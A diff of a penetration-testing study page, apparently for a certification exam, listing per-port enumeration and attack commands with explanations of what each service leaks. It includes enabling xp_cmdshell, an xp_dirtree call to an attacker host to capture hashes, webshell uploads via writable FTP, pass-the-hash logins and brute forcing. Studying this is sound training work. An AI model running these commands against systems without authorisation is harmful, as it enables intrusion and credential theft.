@@ -2,7 +2,7 @@
 
 [← Back to index](../README.md)
 
-Jump to the port. For each service ask: **version → public exploit? anonymous/default creds? what does it leak?**
+Every open port is a conversation the machine is willing to have. This page is what to *say* to each one — but more importantly, **what each service tends to give away and why**, so you know what you're fishing for. For every service, hold the three questions: *what version is it (→ exploit?), does it allow anonymous/default access, and what does it leak?*
 
 | Port | Service | Port | Service |
 |---|---|---|---|
@@ -18,139 +18,138 @@ Jump to the port. For each service ask: **version → public exploit? anonymous/
 ---
 
 ## 21 FTP
+**Why it matters:** FTP's classic win is *anonymous access* — a login of `anonymous:anonymous` that was never meant to be reachable. It gives you files (often creds, source, backups) and sometimes *write* access to a directory that's also the web root — which turns into a webshell upload.
 ```bash
-nmap -p21 --script "ftp-anon,ftp-syst" $IP
-ftp $IP            # try anonymous : anonymous  (or ftp anonymous@$IP)
-# once in: binary ; ls -la ; get <file> ; put <file> (writable? maybe webshell -> web root)
-wget -r ftp://anonymous:anonymous@$IP/   # mirror everything
+nmap -p21 --script "ftp-anon,ftp-syst" $IP     # ftp-anon tells you instantly if anon works
+ftp $IP            # anonymous : anonymous
+wget -r ftp://anonymous:anonymous@$IP/          # mirror everything, read it offline
 ```
-Check the version in `searchsploit` (vsftpd 2.3.4 backdoor, ProFTPD mod_copy, etc.). Writable FTP + known web root = upload a webshell.
+**How to read it / reason:** if you can log in, `ls -la` and pull *everything* — config files and backups here routinely hold passwords for other services. Can you `put` a file? Note whether the FTP root might be served by the web server (`/var/www`, `htdocs`) — if so, upload a webshell and browse to it. Also check the **version**: `vsftpd 2.3.4` (backdoor), ProFTPD `mod_copy` — both are instant footholds via `searchsploit`.
 
 ## 22 SSH
+**Why it matters:** SSH is rarely the *foothold* (modern OpenSSH is solid) — it's usually the *destination* once you've found a credential or private key somewhere else. Treat an open 22 as "where a password I find later will probably work."
 ```bash
-nmap -p22 -sV $IP      # version -> searchsploit (rare foothold; usually a creds target)
-ssh $USER@$IP
+nmap -p22 -sV $IP          # note version for searchsploit (rarely fruitful, but check)
+ssh $USER@$IP              # once you have creds from elsewhere
+chmod 600 id_rsa; ssh -i id_rsa user@$IP   # a private key you looted
 ```
-- Weak creds → `hydra` (last resort). Found a **private key** elsewhere? `chmod 600 id_rsa; ssh -i id_rsa user@$IP`.
-- `user@` enumeration via timing is unreliable on modern OpenSSH — don't waste time.
+**Reasoning:** don't sit brute-forcing SSH early — it's slow and lockout-prone. SSH's role in the box is almost always "I found `john`'s password in a config file → `ssh john@$IP`." Username enumeration via timing is unreliable on current OpenSSH; don't waste time on it.
 
 ## 25 SMTP
+**Why it matters:** mail servers will often *confirm whether a username exists* (VRFY/EXPN/RCPT) — which hands you a **valid user list** for password spraying and AD attacks. That user list is frequently the real prize, not the mail itself.
 ```bash
 nmap -p25 --script "smtp-commands,smtp-enum-users,smtp-open-relay" $IP
-# user enumeration
-smtp-user-enum -M VRFY -U users.txt -t $IP
-nc -nv $IP 25   # VRFY root / EXPN / RCPT TO:<user>
+smtp-user-enum -M RCPT -U users.txt -t $IP     # which of these users exist?
+nc -nv $IP 25      # then: VRFY root  /  RCPT TO:<admin>
 ```
-Harvest valid usernames → password spraying / AD.
+**Reasoning:** a confirmed username is a lead you take *everywhere* — spray it against SMB/WinRM/the web login. Harvesting valid users here is often step one of the AD chain.
 
 ## 53 DNS
+**Why it matters:** a misconfigured DNS server allows a **zone transfer** — it hands you the entire internal DNS map (every hostname, subdomain, internal IP). On an AD box that's a free map of the domain.
 ```bash
-dig axfr @$IP $DOMAIN          # zone transfer (jackpot if allowed)
+dig axfr @$IP $DOMAIN          # the jackpot if AXFR is allowed
 dnsrecon -d $DOMAIN -n $IP
-host -t ns $DOMAIN ; host -t mx $DOMAIN
 ```
+**Reasoning:** if AXFR works, every name it returns is a new target or a vhost to add to `/etc/hosts`. If it refuses, note the version and move on — DNS is rarely a direct foothold otherwise.
 
 ## 80/443 HTTP / HTTPS
-See the full [web attacks](../web/web-attacks.md) page. Minimum first moves:
+**Why it matters:** web is the most common foothold surface, so it gets the most enumeration. The win is one of: a known-CVE in the CMS/version, a login with default creds, an upload feature, or a parameter you can abuse. See the full [web attacks](../web/web-attacks.md) page. First moves:
 ```bash
-whatweb http://$IP ; curl -sI http://$IP           # tech + headers
-# directory brute force
+whatweb http://$IP ; curl -sI http://$IP       # tech stack + headers (server, framework, cookies)
 feroxbuster -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,txt,html
-gobuster dir -u http://$IP -w /usr/share/wordlists/dirb/common.txt -x php,txt
-# vhost / subdomain brute force (add the domain to /etc/hosts first)
-ffuf -u http://$IP -H "Host: FUZZ.$DOMAIN" -w subdomains.txt -fs <baseline-size>
+ffuf -u http://$IP -H "Host: FUZZ.$DOMAIN" -w subdomains.txt -fs <baseline>   # vhosts
 nikto -h http://$IP
 ```
-- View source + comments; check `/robots.txt`, `/sitemap.xml`.
-- Fingerprint the CMS/version → `searchsploit`. Try default creds on any login/admin panel.
-- HTTPS: check the cert (`openssl s_client -connect $IP:443`) for hostnames/emails.
+**How to read it / reason:** fingerprint first — the *stack* decides everything (PHP app vs ASP.NET vs a known CMS). **Always view source and comments** and check `/robots.txt`; devs leak paths and creds there constantly. A version string on the CMS → `searchsploit`. A login panel → default creds + your looted creds. **HTTPS cert** (`openssl s_client -connect $IP:443`) frequently leaks hostnames/emails → usernames and vhosts. If the site looks empty, you probably haven't found the right *vhost* or directory yet — that's an enumeration gap, not a dead box.
 
 ## 88 Kerberos
-Presence of 88 = a **Domain Controller**. Go to [AD enumeration](../active-directory/ad-enumeration.md). Enumerate users (kerbrute), then AS-REP roast / Kerberoast.
+**Why it matters:** port 88 means **this is a Domain Controller** — the whole box is now an Active Directory problem. Pivot your thinking to [AD enumeration](../active-directory/ad-enumeration.md).
 ```bash
-kerbrute userenum -d $DOMAIN --dc $IP users.txt
+kerbrute userenum -d $DOMAIN --dc $IP users.txt    # validate/discover domain users
 ```
+**Reasoning:** on a DC, your early goals are a valid user list (kerbrute/SMTP/LDAP) and then AS-REP roast / Kerberoast. Don't treat it like a standalone — it's the front of a chain.
 
 ## 110/143 POP3 / IMAP
+**Why it matters:** if you have (or guess) mail creds, the mailbox itself often contains passwords, password-reset links, or internal info. Mail is a *content* source.
 ```bash
-nmap -p110,143 -sV $IP
-nc -nv $IP 110   # USER x / PASS y / LIST / RETR 1   (read mail for creds/info)
+nc -nv $IP 110     # USER x / PASS y / LIST / RETR 1   — read the mail for creds/info
 ```
 
 ## 111 RPCbind / NFS
+**Why it matters:** NFS exports let you **mount the target's filesystem**. Beyond reading files, an export with `no_root_squash` is a direct **privesc** primitive (plant a root-owned SUID shell from your box — see [Linux privesc](../privilege-escalation/linux-privesc.md#nfs-no_root_squash)).
 ```bash
-rpcinfo $IP
-showmount -e $IP               # list NFS exports
-mkdir /mnt/nfs; sudo mount -t nfs $IP:/export /mnt/nfs -o nolock
-# no_root_squash export + SUID = privesc (see linux-privesc)
+showmount -e $IP               # list exports — what's shared?
+sudo mount -t nfs $IP:/export /mnt/nfs -o nolock
+cat /etc/exports               # (once on-box) check for no_root_squash
 ```
+**Reasoning:** mount every export, read it for creds, and specifically note any `no_root_squash` — that's a privesc you bank for after you get a shell.
 
 ## 139/445 SMB
+**Why it matters:** SMB is one of the richest services on the exam. It leaks the OS/domain/hostname, often allows **null/guest sessions** (anonymous access to shares and sometimes the user list), hosts **file shares** full of loot, and — with creds — is your path to **remote execution** (psexec/wmiexec) and lateral movement.
 ```bash
-nmap -p445 --script "smb-os-discovery,smb-enum-shares,smb-enum-users,smb-vuln-*" $IP
-netexec smb $IP                                 # OS, domain, signing
-netexec smb $IP -u '' -p '' --shares            # null session shares
+netexec smb $IP                                   # OS, domain, hostname, signing — free fingerprint
+netexec smb $IP -u '' -p '' --shares             # null session: any readable shares?
 netexec smb $IP -u 'guest' -p '' --shares
-smbclient -L //$IP/ -N                          # list shares (null)
-smbclient //$IP/share -N                        # connect; get/put files
-enum4linux-ng -A $IP                            # users, groups, shares, policy
-# with creds:
-netexec smb $IP -u $USER -p $PASS --shares --users --groups
+smbclient //$IP/share -N                          # browse a share anonymously
+enum4linux-ng -A $IP                              # users, groups, shares, password policy
+netexec smb $IP -u $USER -p $PASS --shares --users --groups   # with creds
+nmap -p445 --script smb-vuln-ms17-010 $IP        # EternalBlue check
 ```
-- Check version for EternalBlue (MS17-010): `nmap -p445 --script smb-vuln-ms17-010 $IP`.
-- Writable share → drop a payload or capture hashes (SCF/URL file + Responder).
+**How to read it / reason:** the first `netexec` line gives you the domain and OS for free — note them. A **null or guest session that lists shares** is a flashing light: read every readable share, especially non-default ones, for configs and creds. The **password policy** (`--pass-pol`) governs whether you can safely spray without locking accounts. With creds, SMB becomes execution: a `(Pwn3d!)` from netexec means admin → psexec. Writable share + Responder = hash capture (SCF/URL file).
 
 ## 161 (UDP) SNMP
+**Why it matters:** SNMP is a sleeper. With a guessable community string (`public`/`private`), it dumps **running processes (with passwords visible in command-line arguments)**, user accounts, installed software, and network layout. It's pure handed-to-you intel, and it's on UDP so people skip it.
 ```bash
-nmap -sU -p161 --script snmp-* $IP
-snmpwalk -v2c -c public $IP                      # try community 'public'/'private'
-snmpwalk -v2c -c public $IP 1.3.6.1.4.1.77.1.2.25   # Windows users
-snmpwalk -v2c -c public $IP 1.3.6.1.2.1.25.4.2.1.2  # running processes (creds in cmdline!)
-onesixtyone -c communities.txt $IP               # brute community string
+snmpwalk -v2c -c public $IP                              # everything
+snmpwalk -v2c -c public $IP 1.3.6.1.2.1.25.4.2.1.2       # processes — creds live here
+snmpwalk -v2c -c public $IP 1.3.6.1.4.1.77.1.2.25        # Windows users
+onesixtyone -c communities.txt $IP                       # brute the community string
 ```
-SNMP leaks processes (with passwords in args), users, installed software, network info.
+**Reasoning:** the process list is the gold — admins run scripts with `-p password` on the command line, and SNMP shows it. If `public` fails, brute the community string before giving up.
 
 ## 389/636 LDAP
+**Why it matters:** LDAP *is* the directory. Anonymous binds (and authenticated queries) dump **every domain user and group**, and the `description` field frequently contains a password someone stashed there "temporarily."
 ```bash
-nmap -p389 --script "ldap-search,ldap-rootdse" $IP
-ldapsearch -x -H ldap://$IP -s base namingcontexts
-ldapsearch -x -H ldap://$IP -b "DC=$DOMAIN,DC=local"       # anonymous dump
-netexec ldap $IP -u $USER -p $PASS --users
+ldapsearch -x -H ldap://$IP -s base namingcontexts            # find the base DN
+ldapsearch -x -H ldap://$IP -b "DC=$DOMAIN,DC=local"          # anonymous dump
+netexec ldap $IP -u $USER -p $PASS --users                    # with creds
 ```
-Great for user lists and sometimes `description` fields holding passwords. See [AD enum](../active-directory/ad-enumeration.md).
+**Reasoning:** grep the dump for `description`, `info`, `userPassword`, `comment` — passwords hide in plain sight. The user list feeds AS-REP roasting and spraying. See [AD enum](../active-directory/ad-enumeration.md).
 
 ## 1433 MSSQL
+**Why it matters:** MSSQL with credentials (or SQLi reaching it) gives **command execution** via `xp_cmdshell`, and can be coerced into **leaking the service account's hash** to your Responder. It's often a direct line from "DB creds in a config" to a shell.
 ```bash
-netexec mssql $IP -u $USER -p $PASS
 impacket-mssqlclient $USER:$PASS@$IP -windows-auth
-# inside: enable + run commands
+# enable + run commands:
 EXEC sp_configure 'show advanced options',1; RECONFIGURE;
 EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;
 EXEC xp_cmdshell 'whoami';
-# read files / hash capture
-EXEC xp_dirtree '\\$LHOST\share';     # -> Responder captures the SQL service hash
+# hash capture -> Responder:
+EXEC xp_dirtree '\\$LHOST\share';
 ```
+**Reasoning:** if you landed DB creds anywhere, try them here first — `xp_cmdshell` is often the fastest shell on the box. If the service runs as a privileged account, that `whoami` may already be high-priv.
 
 ## 3306 MySQL
+**Why it matters:** MySQL holds *application* data — the users table with password hashes is often the foothold into the web app, and `FILE` privilege can read/write files on disk.
 ```bash
-mysql -h $IP -u root -p            # try root / no pass / default
-# inside: show databases; use x; show tables; select * from users;
-mysql -h $IP -u root -p -e 'select @@version;'
+mysql -h $IP -u root -p          # try root / no password / defaults
+# inside: show databases; use app; select * from users;   -> hashes to crack
 ```
-Look for app creds in DB tables; check for `FILE` priv (read/write files) and UDF privesc on the local box.
+**Reasoning:** dump the app's users table → crack the hashes → log into the web admin. Check for `FILE` priv (read `/etc/passwd`, write a webshell to the web root).
 
 ## 3389 RDP
+**Why it matters:** with creds (or an NT hash), RDP is a full interactive Windows desktop — sometimes the cleanest way to work a box, and it accepts **pass-the-hash**.
 ```bash
-nmap -p3389 --script rdp-ntlm-info $IP      # leaks hostname/domain
+nmap -p3389 --script rdp-ntlm-info $IP     # leaks hostname/domain even unauthenticated
 xfreerdp /u:$USER /p:$PASS /v:$IP +clipboard /dynamic-resolution
-# pass-the-hash RDP:
-xfreerdp /u:$USER /pth:$NTHASH /v:$IP
+xfreerdp /u:$USER /pth:$NTHASH /v:$IP       # pass-the-hash
 ```
 
 ## 5985/5986 WinRM
+**Why it matters:** WinRM + valid creds for a user in **Remote Management Users** = an instant, stable PowerShell shell with no exploit required. It's the Windows equivalent of SSH, and it's the cleanest foothold when you have creds.
 ```bash
 netexec winrm $IP -u $USER -p $PASS          # "(Pwn3d!)" = you can get a shell
 evil-winrm -i $IP -u $USER -p $PASS
 evil-winrm -i $IP -u $USER -H $NTHASH         # pass-the-hash
 ```
-WinRM + valid creds (user in **Remote Management Users**) = instant interactive shell.
+**Reasoning:** the moment you get any Windows credential, test it against WinRM — if it returns `(Pwn3d!)`, you have a shell in one command. This is frequently how an AD credential turns into a foothold on the next host.
